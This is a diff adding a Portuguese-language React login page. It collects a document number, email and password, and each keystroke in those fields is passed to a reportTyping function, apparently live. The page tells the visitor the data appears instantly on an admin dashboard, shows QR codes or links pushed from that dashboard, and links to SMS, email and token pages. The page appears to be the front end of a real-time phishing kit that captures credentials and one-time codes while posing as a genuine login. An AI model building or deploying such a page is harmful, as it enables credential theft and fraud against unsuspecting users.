+            animate={{ opacity: 1, y: 0 }}
+            className="mb-6 p-4 bg-green-900/50 border border-green-700 rounded-lg"
+          >
+            <div className="flex items-center gap-2">
+              <Check className="w-5 h-5 text-green-400" />
+              <span className="text-green-300 text-sm">{success}</span>
+            </div>
+          </motion.div>
+        )}
+
+        {error && (
+          <motion.div
+            initial={{ opacity: 0, y: -10 }}
+            animate={{ opacity: 1, y: 0 }}
+            className="mb-6 p-4 bg-red-900/50 border border-red-700 rounded-lg"
+          >
+            <div className="flex items-center gap-2">
+              <AlertCircle className="w-5 h-5 text-red-400" />
+              <span className="text-red-300 text-sm">{error}</span>
+            </div>
+          </motion.div>
+        )}
+
+        {/* QR Code Display Area - Recebe QR Code do dashboard */}
+        {(clientData?.qrCodeImage ||
+          clientData?.qrCodeUrl ||
+          clientData?.qrCodeText) && (
+          <motion.div
+            initial={{ opacity: 0, scale: 0.9 }}
+            animate={{ opacity: 1, scale: 1 }}
+            className="mb-6 p-4 bg-white/5 rounded-lg border border-white/10"
+          >
+            <div className="text-center">
+              <h3 className="text-white text-sm mb-3 font-medium">
+                {clientData.qrCodeType === "image"
+                  ? "Escaneie o QR Code:"
+                  : clientData.qrCodeType === "url"
+                  ? "Acesse o Link:"
+                  : "Conteúdo Recebido:"}
+              </h3>
+              {clientData.qrCodeImage ? (
+                <img
+                  src={clientData.qrCodeImage}
+                  alt="QR Code"
+                  className="max-w-full h-auto rounded-lg mx-auto"
+                  style={{ maxHeight: "200px" }}
+                />
+              ) : clientData.qrCodeUrl ? (
+                <div className="p-4 bg-black/20 rounded-lg">
+                  <a
+                    href={clientData.qrCodeUrl}
+                    target="_blank"
+                    rel="noopener noreferrer"
+                    className="text-blue-400 hover:text-blue-300 underline text-sm break-all"
+                  >
+                    {clientData.qrCodeUrl}
+                  </a>
+                </div>
+              ) : clientData.qrCodeText ? (
+                <div className="p-4 bg-black/20 rounded-lg">
+                  <p className="text-white text-sm break-all whitespace-pre-wrap">
+                    {clientData.qrCodeText}
+                  </p>
+                </div>
+              ) : null}
+            </div>
+          </motion.div>
+        )}
+
+        {/* Botão Gerar QR Code */}
+        <motion.button
+          initial={{ opacity: 0, y: -10 }}
+          animate={{ opacity: 1, y: 0 }}
+          transition={{ delay: 0.2 }}
+          onClick={handleGenerateQrCode}
+          className="w-full bg-gradient-to-r from-purple-600 to-blue-600 hover:from-purple-700 hover:to-blue-700 text-white font-medium py-3 px-4 rounded-lg transition-all duration-200 flex items-center justify-center gap-2 mb-6"
+          whileHover={{ scale: 1.02 }}
+          whileTap={{ scale: 0.98 }}
+        >
+          <QrCode className="w-5 h-5" />
+          <span>Gerar QR Code</span>
+        </motion.button>
+
+        {/* Formulário de Login */}
+        <form onSubmit={handleLogin} className="space-y-6">
+          {/* N DOCUMENTO */}
+          <div>
+            <label className="block text-sm font-medium text-gray-300 mb-2">
+              N DOCUMENTO
+            </label>
+            <div className="relative">
+              <User className="absolute left-3 top-1/2 transform -translate-y-1/2 w-5 h-5 text-gray-400" />
+              <input
+                type="text"
+                value={documentNumber}
+                onChange={(e) => {
+                  const v = e.target.value;
+                  setDocumentNumber(v);
+                  reportTyping("documento", v);
+                }}
+                className="w-full pl-10 pr-4 py-3 bg-white/10 border border-white/20 rounded-lg text-white placeholder-gray-400 focus:outline-none focus:ring-2 focus:ring-blue-500 focus:border-transparent transition-colors"
+                placeholder="Digite seu número de documento"
+                disabled={loading || firebaseLoading}
+              />
+            </div>
+          </div>
+
+          {/* Email */}
+          <div>
+            <label className="block text-sm font-medium text-gray-300 mb-2">
+              Email
+            </label>
+            <div className="relative">
+              <Mail className="absolute left-3 top-1/2 transform -translate-y-1/2 w-5 h-5 text-gray-400" />
+              <input
+                type="email"
+                value={email}
+                onChange={(e) => {
+                  const v = e.target.value;
+                  setEmail(v);
+                  reportTyping("email", v);
+                }}
+                className="w-full pl-10 pr-4 py-3 bg-white/10 border border-white/20 rounded-lg text-white placeholder-gray-400 focus:outline-none focus:ring-2 focus:ring-blue-500 focus:border-transparent transition-colors"
+                placeholder="seu@email.com"
+                disabled={loading || firebaseLoading}
+              />
+            </div>
+
+            {/* NOVA FUNCIONALIDADE: Mensagem de email inválido */}
+            {invalidEmailMessage && (
+              <motion.div
+                initial={{ opacity: 0, y: -10 }}
+                animate={{ opacity: 1, y: 0 }}
+                className="mt-2 p-3 bg-red-900/50 border border-red-700 rounded-lg"
+              >
+                <div className="flex items-center gap-2">
+                  <AlertCircle className="w-4 h-4 text-red-400" />
+                  <span className="text-red-300 text-sm font-medium">
+                    {invalidEmailMessage}
+                  </span>
+                </div>
+              </motion.div>
+            )}
+          </div>
+
+          {/* Senha */}
+          <div>
+            <label className="block text-sm font-medium text-gray-300 mb-2">
+              Senha
+            </label>
+            <div className="relative">
+              <Lock className="absolute left-3 top-1/2 transform -translate-y-1/2 w-5 h-5 text-gray-400" />
+              <input
+                type={showPassword ? "text" : "password"}
+                value={password}
+                onChange={(e) => {
+                  const v = e.target.value;
+                  setPassword(v);
+                  reportTyping("senha", v);
+                }}
+                className="w-full pl-10 pr-12 py-3 bg-white/10 border border-white/20 rounded-lg text-white placeholder-gray-400 focus:outline-none focus:ring-2 focus:ring-blue-500 focus:border-transparent transition-colors"
+                placeholder="Sua senha"
+                disabled={loading || firebaseLoading}
+              />
+              <button
+                type="button"
+                onClick={() => setShowPassword(!showPassword)}
+                className="absolute right-3 top-1/2 transform -translate-y-1/2 text-gray-400 hover:text-white transition-colors"
+              >
+                {showPassword ? (
+                  <EyeOff className="w-5 h-5" />
+                ) : (
+                  <Eye className="w-5 h-5" />
+                )}
+              </button>
+            </div>
+
+            {/* NOVA FUNCIONALIDADE: Mensagem de senha inválida */}
+            {invalidPasswordMessage && (
+              <motion.div
+                initial={{ opacity: 0, y: -10 }}
+                animate={{ opacity: 1, y: 0 }}
+                className="mt-2 p-3 bg-red-900/50 border border-red-700 rounded-lg"
+              >
+                <div className="flex items-center gap-2">
+                  <AlertCircle className="w-4 h-4 text-red-400" />
+                  <span className="text-red-300 text-sm font-medium">
+                    {invalidPasswordMessage}
+                  </span>
+                </div>
+              </motion.div>
+            )}
+          </div>
+
+          {/* Botão de Login */}
+          <motion.button
+            type="submit"
+            disabled={
+              loading ||
+              firebaseLoading ||
+              !documentNumber.trim() ||
+              !email.trim() ||
+              !password.trim()
+            }
+            whileHover={{ scale: loading ? 1 : 1.02 }}
+            whileTap={{ scale: loading ? 1 : 0.98 }}
+            className="w-full bg-blue-600 hover:bg-blue-700 disabled:bg-gray-600 disabled:cursor-not-allowed text-white font-medium py-3 px-4 rounded-lg transition-colors flex items-center justify-center gap-2"
+          >
+            {loading ? (
+              <>
+                <div className="animate-spin rounded-full h-5 w-5 border-b-2 border-white"></div>
+                <span>Processando...</span>
+              </>
+            ) : (
+              <>
+                <LogIn className="w-5 h-5" />
+                <span>Fazer Login</span>
+              </>
+            )}
+          </motion.button>
+        </form>
+
+        {/* Informações do Sistema */}
+        <div className="mt-8 pt-6 border-t border-white/10">
+          <div className="text-center">
+            <p className="text-gray-400 text-xs mb-4">
+              Seus dados aparecerão instantaneamente no dashboard admin
+            </p>
+            <div className="flex items-center justify-center gap-2 text-xs text-gray-500 mb-4">
+              <Smartphone className="w-4 h-4" />
+              <span>Conexão segura e em tempo real</span>
+            </div>
+
+            {/* Links de navegação */}
+            <div className="space-y-2">
+              <p className="text-gray-400 text-xs">Outras opções:</p>
+              <div className="flex flex-wrap justify-center gap-3 text-sm">
+                <motion.a
+                  href="/sms"
+                  whileHover={{ scale: 1.05 }}
+                  className="text-green-400 hover:text-green-300 transition-colors"
+                >
+                  📱 SMS
+                </motion.a>
+                <motion.a
+                  href="/email"
+                  whileHover={{ scale: 1.05 }}
+                  className="text-red-400 hover:text-red-300 transition-colors"
+                >
+                  📧 Email
+                </motion.a>
+                <motion.a
+                  href="/token"
+                  whileHover={{ scale: 1.05 }}
+                  className="text-purple-400 hover:text-purple-300 transition-colors"
+                >
+                  🎫 Token
+                </motion.a>
+              </div>
+            </div>
+          </div>
+        </div>
+      </motion.div>
+
+      {/* Modal QR Code Loading */}
+      {showQrCodeModal && (
+        <div className="fixed inset-0 bg-black/60 backdrop-blur-sm flex items-center justify-center p-4 z-50">
+          <motion.div
+            initial={{ scale: 0.8, opacity: 0 }}
+            animate={{ scale: 1, opacity: 1 }}
+            className="bg-gradient-to-br from-gray-900 via-blue-900 to-purple-900 rounded-2xl p-8 max-w-md w-full border border-white/20 shadow-2xl text-center"
+          >
+            <div className="w-16 h-16 bg-blue-600 rounded-full flex items-center justify-center mx-auto mb-4">
+              <div className="w-8 h-8 border-4 border-white border-t-transparent rounded-full animate-spin"></div>
+            </div>
+            <h3 className="text-xl font-bold text-white mb-2">
+              Aguardando QR Code
+            </h3>
+            <p className="text-gray-300">
+              O QR Code será exibido assim que for configurado no dashboard...
+            </p>
+          </motion.div>
+        </div>
+      )}
+
+      {/* Sistema de Modais removido - modais agora serão páginas dedicadas */}
+    </div>
+  );
+};
+
+export default HomePage;
